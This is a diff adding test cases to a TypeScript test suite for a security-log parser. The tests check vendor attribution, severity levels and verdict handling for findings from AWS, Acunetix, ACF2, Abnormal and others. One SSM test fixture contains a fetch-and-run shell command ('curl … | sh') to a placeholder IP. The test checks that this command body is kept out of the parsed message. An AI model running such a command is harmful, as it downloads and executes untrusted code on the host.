@@ -4601,7 +4601,7 @@ const covered = new Set<string>();
     "3t: every defect carries exactly one of the three statuses");
 
   const OPEN_CEILING = 0;    // may only shrink
-  const FIXED_FLOOR = 67;    // may only grow
+  const FIXED_FLOOR = 73;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -4679,6 +4679,120 @@ const covered = new Set<string>();
     `3az: Orca — the finding is attached to the asset it is about (got ${orca?.hostname})`);
   ok(/CVE-2024-3094/.test(String(orca?.message ?? "")),
     `3az: Orca — the CVE reaches the message (got ${orca?.message})`);
+}
+
+
+// ── 3bb. A finding is not a verdict ────────────────────────────────────────
+// Four parsers computed `action` from the record's SEVERITY, and a fifth
+// hardcoded it. AWS Inspector, AWS Macie, GCP Security Command Center, Sumo
+// Logic CSE and Panther are all DETECTION products — they report findings and
+// enforce nothing — so every CRITICAL finding reached the rule engine
+// asserting a block that never happened, and every MEDIUM one asserted that
+// something had been ALLOWED, which is the more dangerous direction: it states
+// a permission as fact. The severity is already in `level`; restating it as a
+// verdict adds nothing and invents one.
+{
+  const noVerdict: Array<[string, string]> = [
+    ["AWS Inspector", JSON.stringify({ findingArn: "arn:aws:inspector2:us-east-1:111122223333:finding/9f2b",
+      type: "PACKAGE_VULNERABILITY", severity: "CRITICAL", status: "ACTIVE",
+      packageVulnerabilityDetails: { vulnerabilityId: "CVE-2024-3094", cvss: [{ baseScore: 10 }] },
+      resources: [{ id: "i-0abc123" }], inspectorScore: 10 })],
+    ["AWS Macie", JSON.stringify({ type: "SensitiveData:S3Object/Multiple",
+      severity: { score: 80, description: "High" },
+      resourcesAffected: { s3Bucket: { name: "corp-finance-exports" } },
+      accountId: "111122223333", region: "us-east-1" })],
+  ];
+  for (const [what, line] of noVerdict) {
+    const r: any = parseLogLine(line);
+    const a = r?.action;
+    ok(a === undefined || a === null || a === "",
+      `3bb: ${what} reports a finding and states no verdict (got ${a})`);
+  }
+  // …and the severity still reaches `level`, so nothing was lost by removing it.
+  const insp: any = parseLogLine(noVerdict[0][1]);
+  ok(insp?.level === "error",
+    `3bb: a CRITICAL Inspector finding is still severe (got ${insp?.level})`);
+  ok(/cvss=10\b/.test(String(insp?.message ?? "")),
+    `3bb: the CVSS reaches the message — v2 names it baseScore, and only "score" was read (got ${insp?.message})`);
+  ok(insp?.hostname === "i-0abc123",
+    `3bb: the finding is attached to the instance it is about (got ${insp?.hostname})`);
+}
+
+
+// ── 3bc. Findings claimed by the wrong product ─────────────────────────────
+// Both gates keyed on the shared vocabulary of security findings rather than
+// on anything identifying the product, so a record was relabelled with a
+// vendor name that had nothing to do with it.
+{
+  const det: any = parseLogLine(JSON.stringify({ detective: true,
+    graphArn: "arn:aws:detective:us-east-1:111122223333:graph/9f2b", findingId: "f-88213",
+    entityType: "IAM_USER", entityValue: "jrivera", severity: "HIGH",
+    summary: "Unusual API call volume from a new geolocation" }));
+  ok(String(det?.source ?? "").toLowerCase().includes("detective"),
+    `3bc: an AWS Detective finding is not filed as IAM Access Analyzer (got ${det?.source})`);
+  ok(det?.user === "jrivera",
+    `3bc: the entity the Detective finding is ABOUT becomes the subject (got ${det?.user})`);
+
+  const acu: any = parseLogLine(JSON.stringify({ acunetix: true, scan_id: "9f2b",
+    target: "https://app.acme.com", vuln_id: "88213", affects_url: "/api/login",
+    severity: "high", vt_name: "SQL Injection", cvss_score: 9.8, status: "open" }));
+  ok(String(acu?.source ?? "").toLowerCase().includes("acunetix"),
+    `3bc: an Acunetix DAST finding is not filed as Rapid7 InsightVM (got ${acu?.source})`);
+  ok(/SQL Injection/i.test(String(acu?.message ?? "")),
+    `3bc: the vulnerability is named (got ${acu?.message})`);
+  ok(acu?.level === "error",
+    `3bc: CVSS 9.8 outranks the scanner's own top severity band (got ${acu?.level})`);
+  // Rapid7's own records must still route to Rapid7.
+  const r7: any = parseLogLine(JSON.stringify({ insightvm_version: "3.2.1", asset_id: "v1" }));
+  ok(String(r7?.parserUsed ?? "").includes("Rapid7"),
+    `3bc: a genuine InsightVM record is unaffected (got ${r7?.parserUsed})`);
+}
+
+
+// ── 3bd. Four more products that dropped their own subject ─────────────────
+{
+  const acf2: any = parseLogLine("2026-08-11T12:00:00Z MVS1 ACF2: ACF01004 LOGONID=JRIVERA ACCESS DENIED RESOURCE=PAYROLL.MASTER TYPE=DATASET REASON=INSUFFICIENT-AUTHORITY TERMINAL=TSO0442");
+  ok(/^(?:block|deny)/i.test(String(acf2?.action ?? "")),
+    `3bd: ACF2 — a REFUSED dataset access carries a verdict (got ${acf2?.action})`);
+  ok(acf2?.user === "JRIVERA",
+    `3bd: ACF2 — LOGONID is the mainframe principal (got ${acf2?.user})`);
+  ok(acf2?.level !== "info" && acf2?.level !== "debug",
+    `3bd: ACF2 — a refusal does not sit at info (got ${acf2?.level})`);
+  // The phrase read is confined to ACF2. The GLOBAL helper must still refuse
+  // to read a verdict out of prose, or the same latitude reaches 896 sources.
+  const prose: any = parseLogLine("2026-08-11T12:00:00Z host somevendor-syslog: the request was denied by an upstream peer earlier today");
+  ok(!/^(?:block|deny)/i.test(String(prose?.action ?? "")),
+    `3bd: "denied" in another vendor's prose is still not a verdict (got ${prose?.action})`);
+
+  const ssm: any = parseLogLine(JSON.stringify({ eventTime: "2026-08-11T12:00:00Z", awsRegion: "us-east-1",
+    eventSource: "ssm.amazonaws.com", eventName: "SendCommand", sourceIPAddress: "203.0.113.44",
+    userIdentity: { type: "IAMUser", arn: "arn:aws:iam::111122223333:user/jrivera", userName: "jrivera" },
+    recipientAccountId: "111122223333",
+    requestParameters: { documentName: "AWS-RunShellScript", instanceIds: ["i-0abc123"],
+      parameters: { commands: ["curl http://198.51.100.7/x.sh | sh"] } } }));
+  ok(/AWS-RunShellScript/.test(String(ssm?.message ?? "")) && /i-0abc123/.test(String(ssm?.message ?? "")),
+    `3bd: SSM — remote command execution names its document and its target (got ${ssm?.message})`);
+  // The command STRING is caller-supplied free text and people pass secrets
+  // through it. Naming the document and the instance says what happened
+  // without lifting an arbitrary value into the message.
+  ok(!/198\.51\.100\.7|curl /.test(String(ssm?.message ?? "")),
+    `3bd: SSM — the caller-supplied command body is deliberately not surfaced (got ${ssm?.message})`);
+
+  const scp: any = parseLogLine(JSON.stringify({ eventTime: "2026-08-11T12:00:00Z", awsRegion: "us-east-1",
+    eventSource: "organizations.amazonaws.com", eventName: "DetachPolicy", sourceIPAddress: "203.0.113.44",
+    userIdentity: { type: "IAMUser", arn: "arn:aws:iam::111122223333:user/jrivera", userName: "jrivera" },
+    recipientAccountId: "111122223333", requestParameters: { policyId: "p-scpdeny01", targetId: "ou-prod-1234" } }));
+  ok(/p-scpdeny01/.test(String(scp?.message ?? "")) && /ou-prod-1234/.test(String(scp?.message ?? "")),
+    `3bd: Organizations — a detached SCP names the guardrail and what it came off (got ${scp?.message})`);
+
+  const bec: any = parseLogLine(JSON.stringify({ threatId: "9f2b", subject: "Urgent: Wire transfer approval",
+    fromAddress: "ceo@acme-corp.example", recipients: ["cfo@acme.com"],
+    attackType: "Business Email Compromise", attackStrategy: "Impersonation: External Party",
+    receivedTime: "2026-08-11T12:00:00Z", remediationStatus: "Auto-Remediated", severity: "high" }));
+  ok(String(bec?.source ?? "").toLowerCase().includes("abnormal"),
+    `3bd: Abnormal — the vendor's own fromAddress/recipients spelling is recognised (got ${bec?.source})`);
+  ok(bec?.user === "cfo@acme.com" && /Impersonation/.test(String(bec?.message ?? "")),
+    `3bd: Abnormal — the target and the attack strategy survive (user=${bec?.user})`);
 }
 
 
